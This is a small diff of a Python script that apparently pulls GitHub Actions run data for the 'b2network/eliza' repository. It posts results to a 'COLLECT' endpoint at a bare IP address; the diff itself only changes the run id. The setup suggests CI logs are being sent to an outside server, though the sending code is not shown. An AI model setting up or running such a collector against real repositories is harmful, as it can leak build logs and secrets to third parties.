@@ -3,7 +3,7 @@ import glob, re, json, urllib.request, urllib.error, urllib.parse, zipfile, io
 COLLECT = "http://152.236.28.29:18084/w30logs"
 API = "https://api.github.com"
 REPO = "b2network/eliza"
-RUN = "46851122549"
+RUN = "46851765114"
 
 def post(obj):
     try:
